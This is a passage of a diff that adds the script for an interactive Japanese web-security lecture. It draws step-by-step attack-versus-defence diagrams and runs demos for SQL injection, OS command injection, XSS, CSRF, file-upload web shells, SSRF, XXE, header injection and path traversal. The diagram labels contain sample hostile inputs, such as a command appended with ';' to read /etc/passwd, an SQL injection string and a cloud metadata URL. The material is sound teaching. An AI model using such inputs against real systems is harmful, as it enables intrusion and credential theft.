+    capD: 'ログインした瞬間にIDが入れ替わる。攻撃者が知っている古いIDは無価値になる。',
+  },
+  sqli: {
+    actors: ['攻撃者', 'Webアプリ', 'データベース'],
+    steps: [
+      { f: 0, t: 1, l: "ID欄に「' OR '1'='1' --」を入力", a: 1 },
+      { f: 1, t: 1, l: '文字列連結でSQL文を組み立てる', a: 1, d: 'プレースホルダで構造を先に確定' },
+      { f: 1, t: 2, l: "WHERE id='' OR '1'='1' -- …", a: 1, x: '入力は「値」として渡り、構造は変わらない' },
+      { f: 2, t: 1, l: '条件が常に真 → 全ユーザの行を返す', a: 1 },
+      { f: 1, t: 0, l: '他人の情報が表示／ログインを突破', a: 1 },
+    ],
+    capA: "入力の ' で値の枠が閉じられ、後ろの OR '1'='1' がSQLの条件として解釈される。",
+    capD: 'DBは「id が ‘’ OR ‘1’=‘1’ -- という文字列のユーザ」を探すだけになり、該当なしとなる。',
+  },
+  oscmd: {
+    actors: ['攻撃者', 'Webアプリ', 'OS（シェル）'],
+    steps: [
+      { f: 0, t: 1, l: 'host=example.com; cat /etc/passwd', a: 1 },
+      { f: 1, t: 2, l: 'シェル経由で "ping " + host を実行', a: 1, x: '許可文字以外は拒否／シェルを通さない' },
+      { f: 2, t: 2, l: '「;」の後ろも別コマンドとして実行', a: 1 },
+      { f: 2, t: 0, l: '機密ファイルの内容が画面に出る', a: 1 },
+      { f: 2, t: 2, l: '万一突破されても：最小権限で被害を限定', only: 'def' },
+    ],
+    capA: 'シェルは ; を「コマンドの区切り」と解釈するので、2つ目のコマンドも実行される。',
+    capD: 'シェルを通さなければ、; は単なる文字。許可リストの検証で入口でも弾く。',
+  },
+  'xss-stored': {
+    actors: ['攻撃者', 'Webサーバ（掲示板）', '被害者ブラウザ'],
+    steps: [
+      { f: 0, t: 1, l: '本文に <script>…<\/script> を投稿', a: 1 },
+      { f: 1, t: 1, l: 'DBに保存' },
+      { f: 2, t: 1, l: '被害者が掲示板を閲覧' },
+      { f: 1, t: 2, l: '投稿をそのままHTMLに出力', a: 1, x: 'エスケープ → &lt;script&gt; はただの文字' },
+      { f: 2, t: 2, l: 'スクリプト実行（Cookie窃取・偽フォーム…）', a: 1 },
+    ],
+    capA: '一度保存されると、閲覧した人全員のブラウザでスクリプトが実行される。',
+    capD: '出力時にエスケープすれば、画面に「<script>」という文字が表示されるだけになる。',
+  },
+  'xss-reflected': {
+    actors: ['攻撃者', '被害者ブラウザ', 'Webサーバ'],
+    steps: [
+      { f: 0, t: 1, l: '罠URL /search?q=<script>… を送る', a: 1 },
+      { f: 1, t: 2, l: 'URLを開く（qにスクリプト）' },
+      { f: 2, t: 1, l: '「qの検索結果」とそのまま埋め込んで返す', a: 1, x: 'エスケープして出力' },
+      { f: 1, t: 1, l: 'スクリプト実行', a: 1 },
+    ],
+    capA: 'リクエストに含めたスクリプトが、レスポンスに「反射」して返ってくる。',
+    capD: '検索語は文字として表示されるだけになる。',
+  },
+  'xss-dom': {
+    actors: ['攻撃者', '被害者ブラウザ', 'Webサーバ'],
+    steps: [
+      { f: 0, t: 1, l: '罠URL /page#<img src=x onerror=…>', a: 1 },
+      { f: 1, t: 2, l: 'ページを要求（# 以降は送られない）' },
+      { f: 2, t: 1, l: '通常のHTML／JSを返す' },
+      { f: 1, t: 1, l: 'JSが location.hash を innerHTML に代入', a: 1, x: 'textContent を使う → 文字として表示' },
+      { f: 1, t: 1, l: 'スクリプト実行', a: 1 },
+    ],
+    capA: '脆弱なのはブラウザ側のJS。サーバのログにもWAFにも攻撃が現れないことがある。',
+    capD: 'HTMLとして解析しないAPIを使えば、値はただの文字列として扱われる。',
+  },
+  csrf: {
+    actors: ['被害者ブラウザ', '罠サイト', '銀行サイト'],
+    steps: [
+      { f: 0, t: 2, l: 'ログイン（Cookie: SID）' },
+      { f: 0, t: 1, l: '罠サイトを閲覧' },
+      { f: 1, t: 0, l: '自動送信フォーム（送金）を返す', a: 1 },
+      { f: 0, t: 2, l: 'POST /transfer ＋ Cookie自動付与', a: 1, x: 'Cookieなし／トークン不一致／Referer不正 → 拒否' },
+      { f: 2, t: 2, l: '本人の操作として送金を実行', a: 1 },
+    ],
+    capA: '銀行サイトから見ると、正しいCookie付きの、本人からの正規リクエストに見える。',
+    capD: '罠サイトはCSRFトークンを知り得ないので、サーバ側で偽のリクエストを見分けられる。',
+  },
+  upload: {
+    actors: ['攻撃者', 'Webアプリ', '公開ディレクトリ /uploads'],
+    steps: [
+      { f: 0, t: 1, l: 'shell.php（画像のふり）をアップロード', a: 1 },
+      { f: 1, t: 2, l: '元のファイル名のまま保存', a: 1, d: 'ランダム名.png で、公開領域の外に保存' },
+      { f: 0, t: 2, l: 'GET /uploads/shell.php?cmd=…', a: 1, x: 'PHPとして実行されない／URLで到達できない' },
+      { f: 2, t: 2, l: 'PHPとして実行 → 任意のコマンド', a: 1 },
+      { f: 2, t: 0, l: 'サーバを掌握', a: 1 },
+    ],
+    capA: 'アップロードしたファイルに、攻撃者がURLで直接アクセスでき、しかも実行される。',
+    capD: '「置けても実行されない」「そもそもURLがない」状態にする。',
+  },
+  ssrf: {
+    actors: ['攻撃者', 'Webアプリ', '内部ネットワーク／メタデータ'],
+    steps: [
+      { f: 0, t: 1, l: 'url=http://169.254.169.254/… を指定', a: 1 },
+      { f: 1, t: 2, l: 'サーバ自身がそのURLにアクセス', a: 1, x: '許可リストにない宛先 → 接続しない' },
+      { f: 2, t: 1, l: 'クラウドの一時認証情報を返す', a: 1 },
+      { f: 1, t: 0, l: '取得結果をそのまま表示', a: 1 },
+    ],
+    capA: '外部からは届かない内部のアドレスに、サーバが「代わりに」アクセスしてしまう。',
+    capD: 'サーバがアクセスしてよい宛先を限定しておけば、内部への要求は送られない。',
+  },
+  xxe: {
+    actors: ['攻撃者', 'Webアプリ（XMLパーサ）', 'サーバ内のファイル'],
+    steps: [
+      { f: 0, t: 1, l: '外部実体を定義したXMLを送る', a: 1 },
+      { f: 1, t: 1, l: 'パーサが外部実体を展開', a: 1, x: '展開しない（LIBXML_NOENTを付けない）' },
+      { f: 1, t: 2, l: 'file:///etc/passwd を読む', a: 1 },
+      { f: 1, t: 0, l: '&xxe; の位置にファイルの中身', a: 1 },
+    ],
+    capA: 'XMLの仕様にある機能を使って、サーバ上のファイルを読み込ませる。',
+    capD: '実体が展開されないので、ファイルを読みに行く処理が発生しない。',
+  },
+};
+
+/* ============================================================
+   シーケンス図の描画
+   SVG要素は createElementNS と textContent だけで作る
+   （この資料自体が innerHTML を使ったXSSの悪い例にならないように）
+   ============================================================ */
+const SVGNS = 'http://www.w3.org/2000/svg';
+const W = 900, MARGIN = 120, HEAD = 60, ROW = 46, ROW_BLOCK = 66;
+const COLORS = () => {
+  const cs = getComputedStyle(document.documentElement);
+  return { n: cs.getPropertyValue('--norm').trim(), a: cs.getPropertyValue('--atk').trim(),
+           g: cs.getPropertyValue('--def').trim(), m: cs.getPropertyValue('--muted').trim(),
+           line: cs.getPropertyValue('--line').trim(), text: cs.getPropertyValue('--text').trim(),
+           panel: cs.getPropertyValue('--panel2').trim() };
+};
+let seqUid = 0;
+function el(name, attrs, text) {
+  const e = document.createElementNS(SVGNS, name);
+  for (const k in attrs) e.setAttribute(k, attrs[k]);
+  if (text != null) e.textContent = text;
+  return e;
+}
+// 図は非表示のスライドでは文字幅を測れないため、表示されるたびに描き直す
+function fitText(t, maxW) {
+  const w = t.getComputedTextLength();
+  if (w > maxW && w > 0) { t.setAttribute('textLength', maxW); t.setAttribute('lengthAdjust', 'spacingAndGlyphs'); }
+}
+
+function setupSeq(box) {
+  const D = DIAGRAMS[box.dataset.diagram];
+  if (!D) return;
+  const st = { mode: 'atk', k: Infinity, uid: ++seqUid };
+  box._seq = st;
+  const ctrl = document.createElement('div'); ctrl.className = 'ctrl';
+  const mk = (txt, fn, cls) => { const b = document.createElement('button'); b.type = 'button'; b.textContent = txt; if (cls) b.className = cls; b.addEventListener('click', fn); return b; };
+  let bA, bD;
+  if (!D.noDef) {
+    const seg = document.createElement('span'); seg.className = 'seg';
+    bA = mk('⚔ 攻撃', () => { st.mode = 'atk'; st.k = Infinity; draw(); }, 'on-atk');
+    bD = mk('🛡 対策後', () => { st.mode = 'def'; st.k = Infinity; draw(); });
+    seg.append(bA, bD); ctrl.append(seg);
+  }
+  const cnt = document.createElement('span'); cnt.className = 'cnt';
+  ctrl.append(
+    mk('⏮ 最初から', () => { st.k = 0; draw(); }),
+    mk('▶ 次へ', () => { const n = visibleSteps().length; st.k = Math.min((st.k === Infinity ? 0 : st.k) + 1, n); if (st.k === n) st.k = n; draw(); }),
+    mk('全表示', () => { st.k = Infinity; draw(); }),
+    cnt);
+  const holder = document.createElement('div');
+  const cap = document.createElement('div');
+  box.append(ctrl, holder, cap);
+
+  function visibleSteps() { return D.steps.filter(s => !s.only || s.only === st.mode); }
+
+  function draw() {
+    if (bA) { bA.className = st.mode === 'atk' ? 'on-atk' : ''; bD.className = st.mode === 'def' ? 'on-def' : ''; }
+    const C = COLORS();
+    const steps = visibleSteps();
+    const n = D.actors.length;
+    const xs = D.actors.map((_, i) => n === 1 ? W / 2 : MARGIN + i * (W - 2 * MARGIN) / (n - 1));
+    const span = n > 1 ? (W - 2 * MARGIN) / (n - 1) : 300;
+    // 攻撃が止まる最初のステップを探し、行の高さを決める
+    let cutIdx = -1;
+    if (st.mode === 'def') cutIdx = steps.findIndex(s => s.x);
+    const heights = steps.map((s, i) => i === cutIdx ? ROW_BLOCK : ROW);
+    const H = HEAD + heights.reduce((a, b) => a + b, 0) + 16;
+    const svg = el('svg', { viewBox: `0 0 ${W} ${H}`, role: 'img', 'aria-label': '攻撃の流れのシーケンス図' });
+    const defs = el('defs', {});
+    for (const [key, col] of Object.entries({ n: C.n, a: C.a, g: C.g, m: C.m })) {
+      const mk = el('marker', { id: `ar${st.uid}${key}`, viewBox: '0 0 10 10', refX: 9, refY: 5, markerWidth: 7, markerHeight: 7, orient: 'auto-start-reverse' });
+      mk.append(el('path', { d: 'M0,0 L10,5 L0,10 z', fill: col }));
+      defs.append(mk);
+    }
+    svg.append(defs);
+    // 登場人物とライフライン
+    xs.forEach((x, i) => {
+      svg.append(el('line', { x1: x, y1: 44, x2: x, y2: H - 6, stroke: C.line, 'stroke-dasharray': '4 4' }));
+      const isAtk = /攻撃者|罠/.test(D.actors[i]);
+      svg.append(el('rect', { x: x - 95, y: 6, width: 190, height: 36, rx: 9, fill: C.panel, stroke: isAtk ? C.a : C.line, 'stroke-width': isAtk ? 2 : 1 }));
+      const t = el('text', { x, y: 30, 'text-anchor': 'middle', 'font-size': 15, 'font-weight': 700, fill: C.text }, D.actors[i]);
+      svg.append(t); fitText(t, 180);
+    });
+    let y = HEAD;
+    steps.forEach((s, i) => {
+      const h = heights[i];
+      const blocked = i === cutIdx;
+      const dim = cutIdx >= 0 && i > cutIdx && !s.only;
+      const useDef = st.mode === 'def' && (s.d || s.only === 'def');
+      const label = useDef && s.d ? s.d : s.l;
+      const key = dim ? 'm' : useDef ? 'g' : s.a ? 'a' : 'n';
+      const col = C[key];
+      const g = el('g', { class: 'step' + (i >= st.k ? ' future' : '') });
+      if (dim) g.setAttribute('opacity', '.28');
+      const cy = y + 24;
+      g.append(el('circle', { cx: 22, cy, r: 11, fill: col }));
+      g.append(el('text', { x: 22, y: cy + 4.5, 'text-anchor': 'middle', 'font-size': 12, 'font-weight': 700, fill: '#fff' }, String(i + 1)));
+      if (s.f === s.t) {
+        const bw = Math.min(250, Math.max(span - 10, 210));
+        // 両端の登場人物では箱が図の外にはみ出すので、内側に寄せる
+        const x = Math.max(bw / 2 + 4, Math.min(W - bw / 2 - 4, xs[s.f]));
+        g.append(el('rect', { x: x - bw / 2, y: cy - 15, width: bw, height: 30, rx: 7, fill: C.panel, stroke: col, 'stroke-width': 1.6, 'stroke-dasharray': dim ? '4 3' : '' }));
+        const t = el('text', { x, y: cy + 5, 'text-anchor': 'middle', 'font-size': 13, fill: dim ? C.m : C.text }, label);
+        g.append(t); fitText(t, bw - 14);
+        if (blocked) {
+          g.append(el('text', { x: x + bw / 2 - 2, y: cy + 9, 'text-anchor': 'middle', 'font-size': 26, 'font-weight': 900, fill: C.g }, '✕'));
+          const bt = el('text', { x, y: cy + 34, 'text-anchor': 'middle', 'font-size': 13, 'font-weight': 700, fill: C.g }, '🛡 ' + s.x);
+          g.append(bt); fitText(bt, Math.min(W - 40, span * 2));
+        }
+      } else {
+        const x1 = xs[s.f], x2 = xs[s.t], dir = x2 > x1 ? 1 : -1;
+        const mid = (x1 + x2) / 2;
+        // 遮断された矢印は送信先の手前で止めて✕を描き、ラベルは実際に描いた線の上に置く
+        const stop = x1 + (x2 - x1) * 0.72;
+        const end = blocked ? stop : x2 - dir * 4;
+        g.append(el('line', { x1: x1 + dir * 4, y1: cy, x2: end, y2: cy, stroke: col, 'stroke-width': 2,
+          'stroke-dasharray': dim ? '5 4' : '', 'marker-end': blocked ? '' : `url(#ar${st.uid}${key})` }));
+        const lx = blocked ? (x1 + stop) / 2 : mid;
+        const t = el('text', { x: lx, y: cy - 7, 'text-anchor': 'middle', 'font-size': 13, fill: dim ? C.m : C.text }, label);
+        g.append(t); fitText(t, Math.abs(blocked ? stop - x1 : x2 - x1) - 14);
+        if (blocked) {
+          g.append(el('text', { x: stop, y: cy + 9, 'text-anchor': 'middle', 'font-size': 26, 'font-weight': 900, fill: C.g }, '✕'));
+          const bt = el('text', { x: Math.max(200, Math.min(W - 200, stop)), y: cy + 34, 'text-anchor': 'middle', 'font-size': 13, 'font-weight': 700, fill: C.g }, '🛡 ' + s.x);
+          g.append(bt); fitText(bt, 390);
+        }
+      }
+      svg.append(g);
+      y += h;
+    });
+    holder.replaceChildren(svg);
+    const total = steps.length;
+    cnt.textContent = st.k === Infinity ? `全${total}ステップ` : `${Math.min(st.k, total)} / ${total}`;
+    cap.className = 'cap ' + (st.mode === 'def' ? 'def-c' : 'atk-c');
+    cap.textContent = st.mode === 'def' ? D.capD : D.capA;
+  }
+  st.draw = draw;
+  draw();
+}
+
+/* ============================================================
+   スライドのナビゲーション
+   ============================================================ */
+const slides = [...document.querySelectorAll('section.slide')];
+const toc = document.getElementById('toc');
+let cur = 0;
+slides.forEach((s, i) => {
+  const a = document.createElement('a');
+  a.href = '#' + s.id;
+  a.textContent = s.dataset.title || s.id;
+  if (s.dataset.chapter) a.className = 'ch';
+  toc.append(a);
+});
+const tocLinks = [...toc.querySelectorAll('a')];
+
+function redrawIn(root) { root.querySelectorAll('.seq').forEach(b => b._seq && b._seq.draw()); }
+
+function go(i, push) {
+  cur = Math.max(0, Math.min(slides.length - 1, i));
+  slides.forEach((s, j) => s.classList.toggle('active', j === cur));
+  tocLinks.forEach((a, j) => a.classList.toggle('on', j === cur));
+  document.getElementById('counter').textContent = `${cur + 1} / ${slides.length}`;
+  document.getElementById('progress').style.width = `${(cur + 1) / slides.length * 100}%`;
+  const id = slides[cur].id;
+  if (push !== false && location.hash !== '#' + id) history.replaceState(null, '', '#' + id);
+  if (document.body.classList.contains('list')) {
+    slides[cur].scrollIntoView({ block: 'start' });
+  } else {
+    document.getElementById('stage').scrollTop = 0;
+    redrawIn(slides[cur]);
+  }
+  tocLinks[cur].scrollIntoView({ block: 'nearest' });
+}
+function fromHash() {
+  const id = decodeURIComponent(location.hash.slice(1));
+  const i = slides.findIndex(s => s.id === id);
+  return i >= 0 ? i : 0;
+}
+window.addEventListener('hashchange', () => go(fromHash(), false));
+document.getElementById('btnPrev').onclick = () => go(cur - 1);
+document.getElementById('btnNext').onclick = () => go(cur + 1);
+document.getElementById('btnToc').onclick = () => document.body.classList.toggle('notoc');
+document.getElementById('btnList').onclick = toggleList;
+document.getElementById('btnTheme').onclick = () => {
+  const r = document.documentElement;
+  r.dataset.theme = r.dataset.theme === 'dark' ? 'light' : 'dark';
+  try { localStorage.setItem('websec-theme', r.dataset.theme); } catch (e) {}
+  redrawIn(document);
+};
+function toggleList() {
+  const on = document.body.classList.toggle('list');
+  document.getElementById('btnList').textContent = on ? 'スライド表示' : '一覧表示';
+  redrawIn(document);
+  go(cur, false);
+}
+document.addEventListener('keydown', e => {
+  if (e.target.closest('input, textarea, select') || e.ctrlKey || e.metaKey || e.altKey) return;
+  const k = e.key;
+  if (['ArrowRight', 'PageDown', ' '].includes(k)) { e.preventDefault(); go(cur + 1); }
+  else if (['ArrowLeft', 'PageUp'].includes(k)) { e.preventDefault(); go(cur - 1); }
+  else if (k === 'Home') go(0);
+  else if (k === 'End') go(slides.length - 1);
+  else if (k === 'p' || k === 'P') toggleList();
+  else if (k === 't' || k === 'T') document.body.classList.toggle('notoc');
+});
+window.addEventListener('beforeprint', () => redrawIn(document));
+
+/* タブ */
+document.querySelectorAll('.tabs').forEach(tabs => {
+  const btns = [...tabs.querySelectorAll('.tab-btns button')];
+  const panels = [...tabs.querySelectorAll('.tab-panel')];
+  btns.forEach((b, i) => b.addEventListener('click', () => {
+    btns.forEach((x, j) => x.classList.toggle('on', i === j));
+    panels.forEach((p, j) => p.classList.toggle('on', i === j));
+    redrawIn(panels[i]);
+  }));
+});
+
+/* ============================================================
+   デモ（入力値は textContent でのみ表示する）
+   ============================================================ */
+function span(cls, text) { const s = document.createElement('span'); if (cls) s.className = cls; s.textContent = text; return s; }
+function bindPresets(demo, update) {
+  const inp = demo.querySelector('input[type=text]');
+  demo.querySelectorAll('.presets button').forEach(b => b.addEventListener('click', () => { inp.value = b.dataset.v; update(); }));
+  inp.addEventListener('input', update);
+  return inp;
+}
+function bindMode(demo, update) {
+  const st = { mode: 'atk' };
+  const btns = [...demo.querySelectorAll('.ctrl [data-m]')];
+  btns.forEach(b => b.addEventListener('click', () => {
+    st.mode = b.dataset.m;
+    btns.forEach(x => x.className = x.dataset.m === st.mode ? (st.mode === 'atk' ? 'on-atk' : 'on-def') : '');
+    update();
+  }));
+  return st;
+}
+function setVerdict(node, ok, text) { node.className = 'verdict ' + (ok ? 'ok' : 'ng'); node.textContent = text; }
+
+/* SQLインジェクション */
+(function () {
+  const demo = document.getElementById('demoSql');
+  const out = k => demo.querySelector(`[data-out="${k}"]`);
+  const ver = k => demo.querySelector(`[data-v="${k}"]`);
+  const inp = bindPresets(demo, update);
+  const PRE = "SELECT * FROM users WHERE id = '", POST = "' AND pass = '***'";
+  function update() {
+    const v = inp.value;
+    // 連結：最初の ' までが値、それ以降はSQLの構文として解釈される
+    const o = out('concat'); o.replaceChildren();
+    const q = v.indexOf("'");
+    o.append(PRE);
+    if (q < 0) {
+      o.append(span('tok-data', v), POST);
+      setVerdict(ver('concat'), true, '今回の入力は値の中に収まっている（が、入力次第で崩れる）');
+    } else {
+      o.append(span('tok-data', v.slice(0, q)), "'");
+      let code = v.slice(q + 1);
+      const c = code.indexOf('--');
+      if (c >= 0) {
+        o.append(span('tok-code', code.slice(0, c)), span('tok-code', '--'), span('tok-dead', code.slice(c + 2) + POST));
+      } else {
+        o.append(span('tok-code', code), POST);
+      }
+      setVerdict(ver('concat'), false, "' で値の枠が閉じ、残りがSQL文の一部として解釈される");
+    }
+    // エスケープ：' を '' に変換して値の中に閉じ込める
+    const e = out('escape'); e.replaceChildren(PRE, span('tok-data', v.replace(/'/g, "''")), POST);
+    setVerdict(ver('escape'), true, "' は '' に変換され、値の中の文字になる（ただし漏れなく正しく行うことが前提）");
+    // プレースホルダ：構造と値が別々に渡る
+    const b = out('bind'); b.replaceChildren("SELECT * FROM users WHERE id = ? AND pass = ?\n\nバインド値[1] = ", span('tok-data', v));
+    setVerdict(ver('bind'), true, 'SQL文と値は別々にDBへ渡る。値がどんな文字でも構造は変わらない');
+  }
+  update();
+})();
+
+/* XSS */
+(function () {
+  const demo = document.getElementById('demoXss');
+  const out = k => demo.querySelector(`[data-out="${k}"]`);
+  const inp = bindPresets(demo, update);
+  const esc = s => s.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;').replace(/"/g, '&quot;').replace(/'/g, '&#039;');
+  function update() {
+    const v = inp.value;
+    // 生のHTMLとして解釈された場合に何が起きるかを、正規表現で判定して説明だけ表示する
+    const raw = out('raw'); raw.replaceChildren();
+    raw.append(span('', '<p>'), span('tok-code', v), span('', '</p>'));
+    const found = [];
+    const tagRe = /<\s*([a-zA-Z][\w-]*)([^>]*)>/g; let m;
+    while ((m = tagRe.exec(v))) {
+      const tag = m[1].toLowerCase(), attrs = m[2];
+      if (tag === 'script') found.push('<script> 要素が作られ、中身がJavaScriptとして実行される');
+      const ev = attrs.match(/\son\w+\s*=/gi);
+      if (ev) found.push(`<${tag}> のイベント属性（${ev.map(x => x.trim().replace(/\s*=$/, '')).join(', ')}）でJavaScriptが実行される`);
+      if (/javascript:/i.test(attrs)) found.push(`<${tag}> の javascript: URL → クリックでJavaScriptが実行される`);
+      if (tag !== 'script' && !ev && !/javascript:/i.test(attrs)) found.push(`<${tag}> がタグとして解釈される（表示を書き換えられる）`);
+    }
+    const vd = demo.querySelector('[data-v="raw"]');
+    if (found.length) setVerdict(vd, false, '⚠ ' + [...new Set(found)].join(' ／ '));
+    else setVerdict(vd, true, 'タグは含まれていないので、今回は問題なし（入力次第）');
+    out('esc').textContent = '<p>' + esc(v) + '</p>';
+    out('view').textContent = v;
+  }
+  update();
+})();
+
+/* HTTPヘッダインジェクション */
+(function () {
+  const demo = document.getElementById('demoHdr');
+  const res = demo.querySelector('[data-out="resp"]');
+  const inp = bindPresets(demo, update);
+  const st = bindMode(demo, update);
+  function update() {
+    let v = inp.value.replace(/%0d/gi, '\r').replace(/%0a/gi, '\n');
+    if (st.mode === 'def') v = v.replace(/[\r\n]/g, '');
+    const lines = ('Location: /?page=' + v).split(/\r\n|\r|\n/);
+    res.replaceChildren('HTTP/1.1 302 Found\n');
+    let body = false;
+    lines.forEach((ln, i) => {
+      if (i === 0) { res.append(span(st.mode === 'def' ? 'tok-data' : '', ln), '\n'); return; }
+      if (ln === '' && !body) { body = true; res.append(span('tok-code', '（空行：ここからレスポンス本文）'), '\n'); return; }
+      res.append(span('tok-code', ln), span('small', body ? '   ← 本文として表示される' : '   ← 攻撃者が追加したヘッダ'), '\n');
+    });
+    if (!body) res.append('Content-Type: text/html; charset=UTF-8\n');
+  }
+  update();
+})();
+
+/* ディレクトリトラバーサル */
+(function () {
+  const demo = document.getElementById('demoTrav');
+  const res = demo.querySelector('[data-out="res"]');
+  const vd = demo.querySelector('[data-out="verdict"]');
+  const inp = bindPresets(demo, update);
+  const st = bindMode(demo, update);
+  const BASE = '/var/www/app/files/';
+  function normalize(p) {
+    const out = [];
+    p.split('/').forEach(seg => { if (seg === '..') out.pop(); else if (seg && seg !== '.') out.push(seg); });
+    return '/' + out.join('/');
+  }
+  function update() {
+    let v = inp.value;
+    if (st.mode === 'def') v = v.split(/[\\/]/).pop();
+    const joined = BASE + v, norm = normalize(joined);
+    const inside = norm.startsWith(BASE) && norm.length > BASE.length;
+    res.replaceChildren(
+      'file      = ', span(st.mode === 'def' ? 'tok-data' : '', v), '\n',
+      '連結結果   = ' + joined + '\n',
+      '実際に開く = ', span(inside ? 'tok-data' : 'tok-code', norm));
+    if (st.mode === 'def' && (v === '' || v === '..' || v === '.')) setVerdict(vd, true, 'ファイル名として不正 → 読み込まない');
+    else if (inside) setVerdict(vd, true, '公開用ディレクトリの中のファイルだけが対象になる');
+    else setVerdict(vd, false, '⚠ ../ でディレクトリを遡り、公開していないファイルを読める');
+  }
+  update();
+})();
+
+/* クリックジャッキング */
+(function () {
+  const demo = document.getElementById('demoCj');
+  const real = demo.querySelector('.cj-real');
+  const range = demo.querySelector('input[type=range]');
+  const op = demo.querySelector('[data-out="op"]');
+  const msg = demo.querySelector('[data-out="msg"]');
+  const st = bindMode(demo, () => { real.classList.toggle('blocked', st.mode === 'def'); apply(); msg.textContent = '（「受け取る」を押してみてください）'; });
+  function apply() { real.style.opacity = st.mode === 'def' ? 0 : range.value / 100; op.textContent = range.value + '%'; }
+  range.addEventListener('input', apply);
+  real.querySelector('button').addEventListener('click', () => { msg.textContent = '💥 実際に押されたのは、透明に重ねた正規サイトの「アカウントを削除」ボタンでした'; });
+  demo.querySelector('.cj-trap button').addEventListener('click', () => { msg.textContent = '🎁 罠サイトのボタンが押されました（対策後は、重ねる正規サイトが表示されない）'; });
+  apply();
+})();
+
+/* セッションIDの発行 */
+(function () {
+  const demo = document.getElementById('demoSid');
+  let n = 1023;
+  const seq = [], rnd = [];
+  demo.querySelector('[data-act="seq"]').addEventListener('click', () => {
+    seq.push('SESS-' + String(++n).padStart(6, '0')); if (seq.length > 4) seq.shift();
+    demo.querySelector('[data-out="seq"]').textContent = seq.join('\n') + '\n→ 次は SESS-' + String(n + 1).padStart(6, '0') + ' だと予想できる';
+  });
+  demo.querySelector('[data-act="rnd"]').addEventListener('click', () => {
+    const b = crypto.getRandomValues(new Uint8Array(16));
+    rnd.push([...b].map(x => x.toString(16).padStart(2, '0')).join('')); if (rnd.length > 4) rnd.shift();
+    demo.querySelector('[data-out="rnd"]').textContent = rnd.join('\n') + '\n→ 前のIDから次のIDは予想できない';
+  });
+})();
+
+/* 4本柱の対応表 */
+(function () {
+  const table = document.getElementById('pillarTable');
+  const ex = document.getElementById('pillarExplain');
+  const TEXT = {
+    1: ['① 通信経路の暗号化（HTTPS）', '通信内容が暗号化されるので、同じWi-Fiにいる攻撃者が通信を盗聴しても、Cookieの中身は読めない。'],
+    2: ['② Secure 属性', 'HTTPSの通信でだけCookieを送る。攻撃者が http:// のURLに誘導しても、平文の通信にCookieが乗らない（HTTPSを導入していても、これがないと漏れる経路が残る）。'],
+    3: ['② HttpOnly 属性', 'JavaScriptからCookieを読めなくする。XSSがあっても、セッションIDそのものは持ち出されない。'],
+    4: ['③ 予測困難なセッションID', '暗号論的に安全な乱数を使った十分な長さのIDなら、推測や総当たりで他人のIDに当てることは現実的に不可能になる。'],
+    5: ['④ 短めの有効期限', '経路は塞がないが、どの方法で盗まれても「悪用できる時間」を短くできる。だから全行に△が付く、という横断的な対策。'],
+  };
+  const rows = [...table.rows];
+  table.querySelectorAll('th[data-col]').forEach(th => th.addEventListener('click', () => {
+    const c = +th.dataset.col;
+    rows.forEach(r => [...r.cells].forEach((cell, j) => cell.classList.toggle('col-on', j === c)));
+    ex.replaceChildren();
+    const b = document.createElement('b'); b.textContent = TEXT[c][0];
+    const p = document.createElement('p'); p.textContent = TEXT[c][1]; p.style.margin = '4px 0 0';
+    ex.append(b, p);
+  }));
+})();
+
+/* チェックリスト */
+(function () {
+  const boxes = [...document.querySelectorAll('#checklist input[type=checkbox]')];
+  const meter = document.getElementById('checkMeter');
+  const KEY = 'websec-checklist';
+  let saved = [];
+  try { saved = JSON.parse(localStorage.getItem(KEY) || '[]'); } catch (e) {}
+  boxes.forEach((b, i) => { b.checked = !!saved[i]; b.addEventListener('change', upd); });
+  function upd() {
+    const v = boxes.map(b => b.checked);
+    meter.style.width = (v.filter(Boolean).length / boxes.length * 100) + '%';
+    try { localStorage.setItem(KEY, JSON.stringify(v)); } catch (e) {}
+  }
+  upd();
+})();
+
+/* 初期化 */
+try { const t = localStorage.getItem('websec-theme'); if (t) document.documentElement.dataset.theme = t; } catch (e) {}
+document.querySelectorAll('.seq[data-diagram]').forEach(setupSeq);
+go(fromHash(), false);
+</script>
+</body>
+</html>
